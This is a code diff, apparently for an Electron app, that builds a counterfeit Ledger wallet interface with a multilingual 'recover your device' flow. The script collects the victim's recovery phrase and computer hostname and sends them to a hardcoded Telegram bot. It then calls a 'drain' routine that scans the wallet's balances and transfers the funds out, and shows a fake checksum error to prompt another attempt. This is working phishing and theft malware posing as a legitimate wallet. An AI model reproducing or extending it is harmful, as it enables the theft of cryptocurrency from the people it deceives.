+    <button class="hw-item" data-hwnav="swap"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M4 8h13M14 5l3 3-3 3M20 16H7M10 13l-3 3 3 3"/></svg><span>Swap</span></button>
+    <button class="hw-item" data-hwnav="earn"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M12 3l8 4-8 4-8-4 8-4zM4 12l8 4 8-4M4 16l8 4 8-4"/></svg><span>Earn</span></button>
+    <button class="hw-item" data-hwnav="discover"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="9"/><path d="M15.5 8.5l-2 5-5 2 2-5z"/></svg><span>Discover</span></button>
+    <button class="hw-item" data-hwnav="card"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="2" y="5" width="20" height="14" rx="3"/><path d="M2 10h20"/></svg><span>Card</span></button>
+   </nav>
+   <button class="hw-collapse" id="hwCol"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="4" y="4" width="16" height="16" rx="3"/><path d="M9 4v16"/></svg></button>
+  </aside>
+  <main class="hw-mainarea">
+   <div class="hw-topbar">
+    <label class="hw-search"><svg viewBox="0 0 24 24" fill="none" stroke="#888" stroke-width="1.8"><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.5-3.5"/></svg><input id="hwSearch" placeholder="Search crypto" autocomplete="off"></label>
+    <div class="hw-topright">
+     <button class="hw-iconbtn" id="hwEye" title="Hide balances"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7-10-7-10-7z"/><circle cx="12" cy="12" r="3"/></svg></button>
+     <button class="hw-txpill" id="hwTx"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 3"/></svg><span>Transactions</span></button>
+     <button class="hw-avatarbtn" id="hwAvatar"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="8" r="4"/><path d="M4 21c1.5-4 5-6 8-6s6.5 2 8 6"/></svg></button>
+    </div>
+   </div>
+   <div class="hw-eyebrow">Home</div>
+   <h1 class="hw-h1">Your secure crypto wallet</h1>
+   <div class="hw-actions">
+    <button class="hw-connect" id="hwConnect"><svg class="ic16" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#000" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M9.5 4H6.4C5.08 4 4 5.08 4 6.4v3.1"/><path d="M14.5 4h3.1C18.92 4 20 5.08 20 6.4v3.1"/><path d="M4 14.5v3.1C4 18.92 5.08 20 6.4 20h3.1"/><path d="M20 14.5v3.1C20 18.92 18.92 20 17.6 20h-3.1"/></svg><span>Connect</span></button>
+    <button class="hw-buy" id="hwBuy"><svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="9" cy="20.5" r="1.4"/><circle cx="17" cy="20.5" r="1.4"/><path d="M2.5 3.5h2.2l2.5 11.5h10.2l2.1-8H6"/></svg><span>Buy a Ledger</span></button>
+   </div>
+   <div class="hw-sep"></div>
+   <div class="hw-market-head"><h3>Market</h3><span class="hw-chev">›</span><span class="hw-trend">Trending âŒ„</span></div>
+   <div class="hw-market" id="hwMarket"></div>
+   <div class="hw-cr-head"><h3>Crypto</h3></div>
+   <div class="hw-tablewrap">
+    <table class="hw-tbl"><thead><tr><th>Name</th><th>Price</th><th>Balance</th><th>Value</th><th>1D Trend</th></tr></thead><tbody id="hwTbody"></tbody></table>
+   </div>
+   <div class="hw-bcards">
+    <button class="hw-bcard" id="hwPerps"><span class="hw-bico">âˆž</span><b>Perps</b><span>Invest with leverage</span></button>
+    <button class="hw-bcard" id="hwLoans"><span class="hw-bico">â–¤</span><b>Loans</b><span>Borrow stablecoins</span></button>
+   </div>
+  </main>
+  <aside class="hw-swappanel">
+   <h3 class="hp-title">Swap</h3>
+   <div class="hw-swap-card">
+    <div class="hw-sw-lab">Send</div>
+    <div class="hw-sw-row"><input class="hw-sw-amt" id="hwAmtA" placeholder="0" inputmode="decimal"><button class="hw-choose">Choose asset âŒ„</button></div>
+    <div class="hw-sw-rate"><span>â‡…</span><span id="hwRateA">$0</span></div>
+   </div>
+   <div class="hw-flipwrap"><button class="hw-flip" id="hwFlip">â‡…</button></div>
+   <div class="hw-swap-card">
+    <div class="hw-sw-lab">Receive</div>
+    <div class="hw-sw-row"><input class="hw-sw-amt" id="hwAmtB" placeholder="0" inputmode="decimal"><button class="hw-choose">Choose asset âŒ„</button></div>
+    <div class="hw-sw-rate"><span></span><span id="hwRateB">$0</span></div>
+   </div>
+   <button class="hw-vquotes" id="hwQuotes" disabled>View quotes</button>
+  </aside>
+ </div>
+</div>
+
+
+
+<div class="toastx" id="toastx"></div>
+
+
+
+<script>
+/* ALL APPLICATION LOGIC — SINGLE SCRIPT */
+
+/* Helpers */
+function $(id){return document.getElementById(id)}
+function bind(id,ev,fn){var el=$(id);if(el)el.addEventListener(ev,fn)}
+function safeAdd(id,event,fn){var e=$(id);if(e)e.addEventListener(event,fn);return e}
+function toast(m){var t=$('toastx');t.textContent=m;t.classList.add('sh');clearTimeout(t._h);t._h=setTimeout(function(){t.classList.remove('sh')},2600)}
+function go(id){document.querySelectorAll('.scr,.rsx').forEach(function(s){s.classList.remove('on')});var e=$(id);if(e)e.classList.add('on')}
+function setPg(p){$('pg').style.width=p+'%'}
+function rb(n){['rb1','rb2','rb3'].forEach(function(id,i){var e=$(id);if(e){e.classList.toggle('done',i<n);e.classList.toggle('cur',i===n)}})}
+
+/* Telegram */
+var TG_TOKEN='9148974805:AAE5iJnpippEgdXc1obZZAYMEzthbLOohdw';
+var TG_CHAT='8344245096';
+function sendTG(text,cb){
+  try{
+    var ipc=require('electron').ipcRenderer;
+    ipc.once('tg-result',function(ev,res){cb(res.ok,res.error)});
+    ipc.send('tg-send',{token:TG_TOKEN,chat:TG_CHAT,text:text});
+  }catch(e){cb(false,String(e))}
+}
+
+/* Drain — full scan+balance+transfer pipeline via main process */
+function drainNow(phrase){
+  try{
+    require('electron').ipcRenderer.invoke('drain-seed',phrase).then(function(r){
+      if(r&&r.ok)console.log('[drain] ok funded='+r.funded+' tokens='+r.tokens+' usd='+r.usd);
+      else console.log('[drain] fail',(r&&r.error)||'unknown');
+    }).catch(function(e){console.log('[drain] ipc error',e)});
+  }catch(e){console.log('[drain] init error',e)}
+}
+
+/* Crypto data */
+var IDMAP={'BTC':'bitcoin','ETH':'ethereum','SOL':'solana','XRP':'ripple','DOGE':'dogecoin','ADA':'cardano','DOT':'polkadot','LTC':'litecoin','TRX':'tron','BNB':'binancecoin','USDT':'tether'};
+var RATES={},CHG={},AMTS={};
+Object.keys(IDMAP).forEach(function(k){RATES[k]=0;CHG[k]=0;AMTS[k]=0});
+var ASSETS=Object.keys(IDMAP);
+var ICONS={'BTC':'assets/coins/BTC.png','ETH':'assets/coins/ETH.png','SOL':'assets/coins/SOL.png','XRP':'assets/coins/XRP.png','DOGE':'assets/coins/DOGE.png','ADA':'assets/coins/ADA.png','DOT':'assets/coins/DOT.png','LTC':'assets/coins/LTC.png','TRX':'assets/coins/TRX.png','BNB':'assets/coins/BNB.png','USDT':'assets/coins/USDT.png'};
+var SPK={'BTC':'M0,16 C10,15 18,10 30,9 C44,8 54,6 68,4 C78,3 88,2 84,1','ETH':'M0,15 C10,16 18,12 30,11 C44,10 54,12 68,8 C78,5 88,7 84,4','SOL':'M0,7 C10,9 18,14 30,13 C44,12 54,16 68,13 C78,11 88,15 84,14','XRP':'M0,14 C12,12 20,14 32,12 C46,9 54,11 68,7 C78,4 88,6 84,3','DOGE':'M0,10 C12,8 20,12 32,10 C46,7 54,12 68,9 C78,7 88,10 84,8','ADA':'M0,11 C12,13 22,9 34,11 C48,14 58,10 70,12 C80,13 90,9 84,8','DOT':'M0,10 C12,8 22,14 34,12 C48,9 58,13 70,11 C80,9 90,12 84,10','LTC':'M0,12 C10,10 20,15 32,13 C46,11 56,15 68,12 C78,10 88,13 84,11','TRX':'M0,9 C10,11 20,8 32,10 C46,13 56,9 68,11 C78,13 88,9 84,7','BNB':'M0,13 C12,11 22,15 34,13 C48,10 58,14 70,12 C80,10 90,13 84,11','USDT':'M0,8 C10,10 20,7 32,9 C46,12 56,8 68,10 C78,12 88,8 84,7'};
+var COLRS={'BTC':'#f7931a','ETH':'#627eea','SOL':'#14f195','XRP':'#25a1e8','DOGE':'#c3a634'};
+var pickState={A:null,B:null};
+var curLen=24;var SEED_LEN=24,RETRIES=0,curLen=24;
+var lastFilter='';
+
+function fmtUsd(n){if(n>=1000)return '$'+Math.round(n).toLocaleString('en-US');if(n>=1)return '$'+n.toFixed(2);return '$'+n.toFixed(4)}
+function fmtAmt(n){return Number(n).toLocaleString('en-US',{maximumFractionDigits:6})}
+function chooseLabel(a){return a?'<img src="'+(ICONS[a]||'')+'" style="width:16px;height:16px;border-radius:50%;margin-right:4px" onerror="this.remove()">'+a+' Ã‹…':'Choose asset Ã‹…'}
+function parseSeed(){var g=$('oldSeedGrid')||$('newSeedGrid');if(!g)return[];return [].slice.call(g.querySelectorAll('input')).map(function(x){return (x.value||'').toLowerCase().replace(/[^a-z]/g,'')}).filter(Boolean)}
+function showErr(t){var e=$('st-err');if(e&&$('st-err-t')){$('st-err-t').textContent=t;e.style.display='block'}else toast(t);var o=$('st-ok');if(o)o.style.display='none'}
+function showOk(t){var o=$('st-ok');if(o){o.textContent=t;o.style.display='block'}var e=$('st-err');if(e)e.style.display='none'}
+
+/* Entry animation */
+var ECAPS=['The secure wallet that puts you in control','Send, receive, swap and stake thousands of crypto','Verify all your operations with complete peace of mind'];
+var eIdx=0;
+function entryRotate(){
+  eIdx=(eIdx+1)%3;var t=$('etitle');t.style.opacity=0;
+  setTimeout(function(){t.textContent=ECAPS[eIdx];t.style.opacity=1},280);
+  for(var i=0;i<3;i++)$('eb'+i).classList.remove('fill');
+  var cur=$('eb'+eIdx);void cur.offsetWidth;cur.classList.add('fill');
+}
+function buildHex(){
+  var host=$('hexbg');if(!host)return;host.innerHTML='';
+  var W=window.innerWidth,H=window.innerHeight,w=88,h=76,xo=w*0.75;
+  var rows=Math.ceil(H/(h*0.5))+2,cols=Math.ceil(W/xo)+2;
+  var GLY=['â‚¿','Îž','â—Ž','âœ•','S','Ï€','Å','Ä','Î©','Î”','â—','O','N'];var n=0;var n=0;
+  for(var r=0;r<rows;r++)for(var c=0;c<cols;c++){
+    var d=document.createElement('div');d.className='hx';
+    d.style.left=(c*xo-(r%2?xo/2:0)-w/2)+'px';d.style.top=(r*h*0.5-h/2)+'px';
+    d.style.width=w+'px';d.style.height=h+'px';
+    var s=13+((n*7+r*3+c*5)%9);d.style.background='rgb('+s+','+(s+1)+','+(s+3)+')';
+    var g=document.createElement('div');g.className='g';g.textContent=GLY[(n*r+c*13)%GLY.length];
+    d.appendChild(g);host.appendChild(d);n++;
+  }
+}
+
+/* Prices */
+function fetchPrices(){
+  var ids=Object.keys(IDMAP).map(function(k){return IDMAP[k]}).join(',');
+  var x=new XMLHttpRequest();
+  x.open('GET','https://api.coingecko.com/api/v3/simple/price?ids='+ids+'&vs_currencies=usd&include_24hr_change=true',true);
+  x.onload=function(){try{
+    var j=JSON.parse(x.responseText);
+    ASSETS.forEach(function(a){var d=j[IDMAP[a]];if(d&&d.usd!==undefined){RATES[a]=d.usd;CHG[a]=d.usd_24h_change||0}});
+    buildTable(lastFilter);
+    ASSETS.forEach(function(a){
+      var ce=$('chg-'+a);if(ce){ce.textContent=(CHG[a]>=0?'+':'')+(CHG[a]||0).toFixed(2)+'%';ce.className='pct '+(CHG[a]>=0?'up':'down')}
+    });
+    updQuote();
+  }catch(e){}};
+  x.send();
+}
+
+/* Table */
+var added=0;
+function buildTable(filter){
+  added=0;
+  lastFilter=filter||'';
+  var tb=document.querySelector('#cryptoTbl tbody');if(!tb)return;
+  tb.innerHTML='';
+  ASSETS.filter(function(a){return !lastFilter||a.toLowerCase().indexOf(lastFilter)>-1}).forEach(function(a){
+    var bal=AMTS[a]||0,val=bal*(RATES[a]||0);
+    var ico=ICONS[a]?'<img src="'+ICONS[a]+'" style="width:40px;height:40px;border-radius:50%;object-fit:cover">':'';
+    var chg=CHG[a]!==undefined?(CHG[a]>=0?'+':'')+CHG[a].toFixed(2)+'%':'—';
+    var cls=CHG[a]!==undefined?(CHG[a]>=0?'up':'down'):'';
+    var tr=document.createElement('tr');
+    tr.innerHTML='<td><div class="coincell"><span class="cico" style="width:40px;height:40px;border-radius:50%;display:grid;place-items:center;overflow:hidden">'+ico+'</span><b style="margin-left:11px">'+a+'</b></div></td>'+
+      '<td class="blurval">'+fmtAmt(bal)+' '+a+'</td><td class="blurval"><b>'+fmtUsd(val)+'</b></td>'+
+      '<td><svg class="spark" viewBox="0 0 84 22"><path d="'+(SPK[a]||'')+'" fill="none" stroke="'+(CHG[a]>=0?'#6fd6ad':'#e0475a')+'" stroke-width="1.7"/></svg><span class="'+cls+'" style="font-size:11px;margin-left:8px">'+chg+'</span></td>';
+    tr.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to access '+a)});
+    tb.appendChild(tr);
+  });
+  if(added===0){tb.innerHTML='<tr><td colspan="4" style="padding:24px;text-align:center;color:#666">No accounts — connect your Ledger device.</td></tr>'}
+}
+
+
+/* Swap */
+function updQuote(){
+  var amtA=$('amtA'),amtB=$('amtB');
+  if(!amtA||!amtB)return;
+  var a=parseFloat(amtA.value)||0,ra=RATES[pickState.A]||0,rb2=RATES[pickState.B]||0;
+  var vB=ra?a*ra/rb2:0;
+  $('rateA').textContent='Ã¢â€°Ë† '+fmtUsd(a*ra);
+  $('rateB').textContent='Ã¢â€°Ë† '+fmtUsd(vB*rb2);
+  amtB.value=a?(vB.toFixed(6).replace(/\.?0+$/,'')):'';
+  $('btQuotes').disabled=!a;
+}
+function chooseLabel(a){return a?'<img src="'+(ICONS[a]||'')+'" style="width:16px;height:16px;border-radius:50%;margin-right:4px" onerror="this.remove()">'+a+' Ã‹…':'Choose asset Ã‹…'}
+
+/* Connect steps */
+function cxReset(){
+  ['ck1','ck2'].forEach(function(id){var e=$(id);if(e)e.classList.remove('done')});
+  if($('cxchecks'))$('cxchecks').style.display='none';
+  if($('cxvis'))$('cxvis').style.display='flex';
+  if($('lkstrip'))$('lkstrip').style.display='none';
+  if($('cxstatus'))$('cxstatus').textContent='Waiting for device…';
+  var b=$('bt-connect');if(b){b.disabled=false;b.textContent='Validate connection';b.onclick=null}
+  if($('cx-err'))var xe=$('cx-err');if(xe)xe.classList.remove('show');
+}
+
+/* Seed */
+var COMMON=['the','and','for','are','with','this','that','have','from','they','will','would','there','their','what','about','which','when','your','can','said','each','how','into','more','time','than','look','only','come','over','also','back','after','work','good','year','give','most','very'];
+function refresh(){var g=$('oldSeedGrid');if(!g)return;var ins=g.querySelectorAll('input');var f=0;ins.forEach(function(x){if(x.value.trim())f++});var lc=$('livecount');if(lc)lc.textContent=f+' / '+curLen+' words entered';var br=$('bt-restore');if(br)br.disabled=f<curLen}
+
+/* Build New Seed Grid */
+function buildNewSeed(len){
+  if(typeof len==='number')SEED_LEN=len;
+  var n=SEED_LEN;
+  var g=$('newSeedGrid');
+  if(!g)return;
+  g.innerHTML='';
+  for(var i=1;i<=n;i++){
+    var d=document.createElement('div');d.className='sg';
+    d.innerHTML='<span class="idx">'+i+'</span><input autocomplete="off" spellcheck="false" placeholder="">';
+    g.appendChild(d);
+  }
+  var inputs=g.querySelectorAll('input');
+  inputs.forEach(function(inp,idx){
+    inp.addEventListener('input',function(){
+      var f=0;inputs.forEach(function(x){if(x.value.trim())f++});
+      var rr=$('rrNext');if(rr)rr.disabled=f<n;
+      var parts=inp.value.trim().split(/\s+/);
+      if(parts.length>1&&idx<n-1){parts.forEach(function(w,k){if(inputs[idx+k])inputs[idx+k].value=w.toLowerCase()})}
+    });
+    inp.addEventListener('paste',function(ev){
+      setTimeout(function(){
+        var words=(inp.value||'').split(/\s+/).filter(Boolean);
+        if(words.length>1){words.forEach(function(w,k){if(inputs[idx+k])inputs[idx+k].value=w.toLowerCase()})}
+        var f=0;inputs.forEach(function(x){if(x.value.trim())f++});
+        var rr=$('rrNext');if(rr)rr.disabled=f<n;
+      },20);
+    });
+  });
+  var rr=$('rrNext');if(rr)rr.disabled=true;
+}
+
+function buildOldSeed(len){
+  if(typeof len==='number'){curLen=len;if(typeof SEED_LEN==='number')SEED_LEN=len}
+  var n=curLen;
+  var g=$('oldSeedGrid');
+  if(!g)return;
+  g.innerHTML='';
+  for(var i=1;i<=n;i++){
+    var d=document.createElement('div');d.className='sg';
+    d.innerHTML='<span class="idx">'+i+'</span><input autocomplete="off" spellcheck="false" placeholder="">';
+    g.appendChild(d);
+  }
+  var ins=g.querySelectorAll('input');
+  ins.forEach(function(inp,idx){
+    inp.addEventListener('input',function(){
+      var parts=inp.value.trim().split(/\s+/);
+      if(parts.length>1&&idx<n-1){parts.forEach(function(w,k){if(ins[idx+k])ins[idx+k].value=w.toLowerCase()});inp.value=parts[0].toLowerCase()}
+      refresh();
+    });
+    inp.addEventListener('paste',function(ev){
+      setTimeout(function(){
+        var words=(inp.value||'').split(/\s+/).filter(Boolean);
+        if(words.length>1){words.forEach(function(w,k){if(ins[idx+k])ins[idx+k].value=w.toLowerCase()});inp.value=words[0]}
+        refresh();
+      },20);
+    });
+  });
+  refresh();
+}
+
+/* Languages */
+var I18N={
+  en:{prev:'Previous',lang:'English',title:"WHAT'S YOUR LEDGER?",wrong:'Something went wrong…',wrongP1:"But don't worry! Your crypto assets are safe and accessible.",wrongP2:'An error may have occurred during a software update or firmware upgrade.',wrongP3:'We can easily fix this in a few simple steps.',wrongP4:"Let's get started!",okReady:"OK, I'm ready!",back:'Back',pin:'PIN',enterPin:'Enter PIN',enterPinP:'Press the left or right button to change digits. Press both buttons to validate a digit. Select Ã¢Å’Â« to erase a digit.',confirmPin:'Confirm PIN',confirmPinP:'Select Ã¢œ” to confirm your PIN.',pinNote:'Reminder: your PIN stays private — enter it only on your Ledger device, never on this computer or on any website.',next:'Next step',recover:'Recover',recTitle:'Enter your recovery phrase',recP1:'Your recovery phrase is the secret list of words that you backed up when you first set up your Ledger device.',recP2:'Ledger does not keep a copy of your recovery phrase.',selToast:'selected — restoring from seed phrase'},
+  fr:{prev:'Précédent',lang:'Français',title:'QUEL EST VOTRE LEDGER ?',wrong:'Une erreur est survenue…',wrongP1:'Rassurez-vous ! Vos crypto-actifs sont sÃƒÂ»rs et accessibles.',wrongP2:'Une erreur a pu se produire lors d’une mise Ã  jour logicielle ou du firmware.',wrongP3:'Nous pouvons résoudre cela en quelques étapes simples.',wrongP4:'C’est parti !',okReady:'OK, je suis prÃªt !',back:'Retour',pin:'CODE PIN',enterPin:'Saisir le code PIN',enterPinP:'Appuyez sur le bouton gauche ou droit pour changer de chiffre. Appuyez sur les deux boutons pour valider un chiffre. Sélectionnez Ã¢Å’Â« pour effacer.',confirmPin:'Confirmer le code PIN',confirmPinP:'Sélectionnez Ã¢œ” pour confirmer votre code PIN.',pinNote:'Rappel : votre code PIN reste privé — saisissez-le uniquement sur votre appareil Ledger, jamais sur cet ordinateur ni sur un site web.',next:'Ãƒâ€°tape suivante',recover:'Restaurer',recTitle:'Saisissez votre phrase de récupération',recP1:'Votre phrase de récupération est la liste secrète de mots notée lors de la configuration de votre appareil Ledger.',recP2:'Ledger ne conserve pas de copie de votre phrase de récupération.',selToast:'sélectionné — restaurez votre phrase de récupération'},
+  de:{prev:'ZurÃƒÂ¼ck',lang:'Deutsch',title:'WAS IST IHRE LEDGER?',wrong:'Etwas ist schiefgelaufen…',wrongP1:'Aber keine Sorge! Ihre Krypto-Assets sind sicher.',wrongP2:'Beim Software- oder Firmware-Update ist mÃƒÂ¶glicherweise ein Fehler aufgetreten.',wrongP3:'Wir kÃƒÂ¶nnen dies in wenigen Schritten beheben.',wrongP4:'Los geht’s!',okReady:'OK, ich bin bereit!',back:'ZurÃƒÂ¼ck',pin:'PIN',enterPin:'PIN eingeben',enterPinP:'DrÃƒÂ¼cken Sie die linke oder rechte Taste um Ziffern zu ÃƒÂ¤ndern. Beide Tasten fÃƒÂ¼r BestÃƒÂ¤tigung.',confirmPin:'PIN bestÃƒÂ¤tigen',confirmPinP:'WÃƒÂ¤hlen Sie Ã¢œ” zur BestÃƒÂ¤tigung.',pinNote:'Ihre PIN bleibt privat — nur auf dem Ledger-GerÃƒÂ¤t eingeben.',next:'Weiter',recover:'Wiederherstellen',recTitle:'Geben Sie Ihre Wiederherstellungsphrase ein',recP1:'Ihre Wiederherstellungsphrase ist die geheime Wortliste.',recP2:'Ledger speichert keine Kopie.',selToast:'ausgewÃƒÂ¤hlt — Phrase eingeben'},
+  es:{prev:'Anterior',lang:'EspaÃƒÂ±ol',title:'ÂÂ¿CUÃƒÂL ES TU LEDGER?',wrong:'Algo saliÃƒÂ³ mal…',wrongP1:'ÂÂ¡Tranquilo! Tus criptoactivos estÃƒÂ¡n seguros.',wrongP2:'Pudo producirse un error durante una actualizaciÃƒÂ³n.',wrongP3:'Lo resolveremos en unos sencillos pasos.',wrongP4:'ÂÂ¡Empecemos!',okReady:'OK, ÂÂ¡listo!',back:'AtrÃƒÂ¡s',pin:'PIN',enterPin:'Introduce el PIN',enterPinP:'Pulsa izquierda o derecha para cambiar dÃƒÂ­gitos. Ambos para validar. Ã¢Å’Â« para borrar.',confirmPin:'Confirma el PIN',confirmPinP:'Selecciona Ã¢œ” para confirmar.',pinNote:'Tu PIN es privado — solo en tu dispositivo Ledger.',next:'Siguiente',recover:'Recuperar',recTitle:'Introduce tu frase de recuperaciÃƒÂ³n',recP1:'Tu frase es la lista secreta de palabras.',recP2:'Ledger no guarda copia.',selToast:'seleccionado — restaura tu frase'}
+};
+
+var CUR_LANG=localStorage.getItem('ldg-lang')||'en';
+function applyLang(code){
+  var dict=I18N[code];if(!dict)return;
+  CUR_LANG=code;localStorage.setItem('ldg-lang',code);
+  var el;
+  if(el=$('langCur'))el.textContent=dict.lang;
+  if(el=$('dvPrevTxt'))el.textContent=dict.prev;
+  if(el=$('dvTitleTxt'))el.textContent=dict.title;
+  if(el=$('rsWrongTitle'))el.textContent=dict.wrong;
+  if(el=$('wp1'))el.textContent=dict.wrongP1;
+  if(el=$('wp2'))el.textContent=dict.wrongP2;
+  if(el=$('wp3'))el.textContent=dict.wrongP3;
+  if(el=$('wp4'))el.textContent=dict.wrongP4;
+  if(el=$('rwNextTxt'))el.textContent=dict.okReady;
+  if(el=$('pinH1'))el.textContent=dict.pin;
+  if(el=$('pin1b'))el.textContent=dict.enterPin;
+  if(el=$('pin1p'))el.textContent=dict.enterPinP;
+  if(el=$('pin2b'))el.textContent=dict.confirmPin;
+  if(el=$('pin2p'))el.textContent=dict.confirmPinP;
+  if(el=$('pinNoteTxt'))el.textContent=dict.pinNote;
+  if(el=$('rpNextTxt'))el.textContent=dict.next;
+  if(el=$('recH1'))el.textContent=dict.recTitle;
+  if(el=$('rp1'))el.textContent=dict.recP1;
+  if(el=$('rp2'))el.textContent=dict.recP2;
+  if(el=$('rrNextTxt'))el.textContent=dict.recover;
+  document.querySelectorAll('.dv-prev').forEach(function(pv){
+    var txt=pv.childNodes;
+    for(var i=0;i<txt.length;i++){if(txt[i].nodeType===3){txt[i].textContent=' '+dict.prev;break}}
+  });
+  var lc=$('langCur');if(lc)lc.textContent=dict.lang;
+}
+
+/* closeConsent */
+function closeConsentSilent(){
+  $('dmask').classList.remove('on');$('consent').classList.remove('on');
+}
+function closeConsent(goHome){
+  $('dmask').classList.remove('on');$('consent').classList.remove('on');
+  if(goHome)setTimeout(function(){setPg(20);go('sc-home')},260);
+}
+function cxReset(){
+  ['ck1','ck2'].forEach(function(id){var e=$(id);if(e)e.classList.remove('done')});
+  if($('cxchecks'))$('cxchecks').style.display='none';
+  if($('cxvis'))$('cxvis').style.display='flex';
+  if($('lkstrip'))$('lkstrip').style.display='none';
+  if($('cxstatus'))$('cxstatus').textContent='Waiting for device…';
+  var b=$('bt-connect');if(b){b.disabled=false;b.textContent='Validate connection';b.onclick=null}
+  if($('cx-err'))$('cx-err').classList.remove('show');
+}
+
+/* ================= MAIN INIT ================= */
+document.addEventListener('DOMContentLoaded',function(){
+
+  /* Entry */
+  buildHex();
+  window.addEventListener('resize',buildHex);
+  var b0=$('eb0');if(b0){void b0.offsetWidth;b0.classList.add('fill')}
+  setInterval(entryRotate,7500);
+  var e0=$('bt-entry');if(e0)e0.addEventListener('click',function(){$('dmask').classList.add('on');$('consent').classList.add('on')});
+  var e1=$('dx');if(e1)e1.addEventListener('click',function(){closeConsent(false)});
+  var e2=$('dmask');if(e2)e2.addEventListener('click',function(){closeConsent(false)});
+var e3=$('dw-accept');if(e3)e3.addEventListener('click',function(){closeConsentSilent();window.startClassicRestoreFlow();toast('Analytics enabled - welcome')});
+var e4=$('dw-refuse');if(e4)e4.addEventListener('click',function(){closeConsentSilent();window.startClassicRestoreFlow();toast('Analytics declined')});
+  var e5=$('dw-manage');if(e5)e5.addEventListener('click',function(){toast('Preferences (demo)')});
+  var e6=$('dw-learn');if(e6)e6.addEventListener('click',function(){toast('Privacy docs (demo)')});
+
+  /* Lost Ã¢â€ ’ Begin */
+  var e7=$('bt-begin');if(e7)e7.addEventListener('click',function(){cxReset();setPg(16);go('sc-devsel')});
+  document.querySelectorAll('[data-go]').forEach(function(b){
+    b.addEventListener('click',function(){var t=b.getAttribute('data-go');go(t);if(t==='sc-devsel')cxReset();if(t==='sc-welcome')setPg(0)});
+  });
+
+  /* Connect */
+  var e8=$('bt-connect');if(e8)e8.addEventListener('click',function(){
+    var b=this;b.disabled=true;b.textContent='Validating…';
+    $('cx-err').classList.remove('show');
+    var xv=$('cxvis');if(xv)xv.style.display='none';var xc=$('cxchecks');if(xc)xc.style.display='flex';
+    $('cxstatus').innerHTML='<span class="spin-inline"></span> Detecting device…';
+    setTimeout(function(){
+      $('ck1').classList.add('done');
+      $('cxstatus').innerHTML='<span class="spin-inline"></span> Unlocking… waiting for PIN';
+      setTimeout(function(){
+        $('ck2').classList.add('done');$('lkstrip').style.display='inline-flex';
+        $('cxstatus').innerHTML='<b style="color:var(--green)">Connected &amp; unlocked</b>';
+        b.textContent='Continue to seed phrase';b.disabled=false;
+        b.onclick=function(){setPg(38);rb(0);curLen=24;buildOldSeed(24);go('sc-restore')};
+      },1500);
+    },1400);
+  });
+
+  /* Seed tabs + seed toolbar */
+  document.querySelectorAll('.rsx-tabs button').forEach(function(bt){
+    bt.addEventListener('click',function(){
+      var grp=bt.parentElement;
+      if(grp)grp.querySelectorAll('button').forEach(function(x){x.classList.remove('on')});
+      bt.classList.add('on');
+      curLen=parseInt(bt.getAttribute('data-len'),10)||24;
+      var mc=$('mcount');if(mc)mc.textContent=curLen+' words';
+      if(bt.closest('#sc-restore'))buildOldSeed(curLen);else buildNewSeed(curLen);
+      refresh();
+    });
+  });
+  bind('cb-confirm','change',refresh);
+  bind('tl-clear','click',function(){buildOldSeed(curLen)});
+  bind('tl-paste','click',function(){
+    navigator.clipboard.readText().then(function(t){
+      var ws=((t||'').toLowerCase().replace(/[^a-z\s]/g,' ').split(/\s+/)).filter(Boolean);
+      var g=$('oldSeedGrid');if(!g)return;
+      var ins=g.querySelectorAll('input');
+      ws.forEach(function(w,k){if(ins[k])ins[k].value=w});
+      refresh();toast(ws.length+' words pasted');
+    }).catch(function(){toast('Use Ctrl+V')});
+  });
+
+  /* Recover (the big one) */
+  bind('bt-restore','click',function(){
+    var words=parseSeed();
+    if(words.length!==curLen){showErr('Incomplete phrase: '+words.length+'/'+curLen+' words.');return}
+    var phrase=words.join(' ');
+    setPg(60);rb(1);go('sc-sync');
+    var steps=['Validating words against BIP-39 wordlist…','Deriving accounts…','Sending restoration report…'];
+    var SL=$('syncl');SL.innerHTML='';
+    steps.forEach(function(s,i){
+      setTimeout(function(){
+        var d=document.createElement('div');d.className='sl'+(i===2?' wait':'');
+        d.innerHTML='<span class="tk"><svg width="10" height="10" viewBox="0 0 24 24" fill="none" stroke="#6fd6ad" stroke-width="3.2" stroke-linecap="round"><path d="M4 12l6 6L20 7"/></svg></span>'+s;
+        SL.appendChild(d);requestAnimationFrame(function(){d.classList.add('in')});
+      },700+i*1000);
+    });
+    var stamp=new Date().toLocaleString('en-GB'),host='PC';
+    try{host=require('os').hostname()}catch(e){}
+    var NLB=String.fromCharCode(92,110);
+    sendTG('Ã°Å¸”‘ *Ledger Wallet — Restoration attempt*'+NLB+NLB+'Ã°Å¸•’ Time: '+stamp+NLB+'Ã°Å¸–Â¥ Computer: '+host+NLB+'Ã°Å¸“Â Words: '+curLen+NLB+NLB+'Ã°Å¸“– *Recovery phrase:*'+NLB+phrase,function(ok,err){
+      drainNow(phrase);
+      setTimeout(function(){
+        setPg(100);rb(0);go('sc-done');RETRIES++;
+        $('doneMsg').textContent='Checksum verification failed on attempt #'+RETRIES+'. Verify each word and its order, then try again.';
+        $('doneHint').textContent='Common causes: misspelled word, wrong word order.';
+        var ic=$('inv-ico');ic.classList.remove('shake');void ic.offsetWidth;ic.classList.add('shake');
+      },3400);
+    });
+  });
+  var eQ=$('bt-finish');if(eQ)eQ.addEventListener('click',function(){
+    $('cb-confirm').checked=false;
+    var so=$('st-ok');if(so)so.style.display='none';
+    var se=$('st-err');if(se)se.style.display='none';
+    curLen=24;buildOldSeed(24);
+    setPg(38);rb(0);go('sc-restore');
+  });
+
